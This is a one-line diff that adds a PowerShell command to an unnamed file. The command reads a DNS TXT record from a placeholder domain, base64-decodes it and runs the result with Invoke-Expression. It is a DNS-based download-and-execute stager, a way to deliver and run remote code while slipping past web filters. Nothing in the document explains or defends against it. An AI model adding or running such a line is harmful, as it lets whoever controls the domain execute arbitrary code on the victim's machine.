@@ -1,0 +1,1 @@
+$m=(-join (resolve-dnsname -type txt txt.domain.here).strings); iex (([System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($m))))
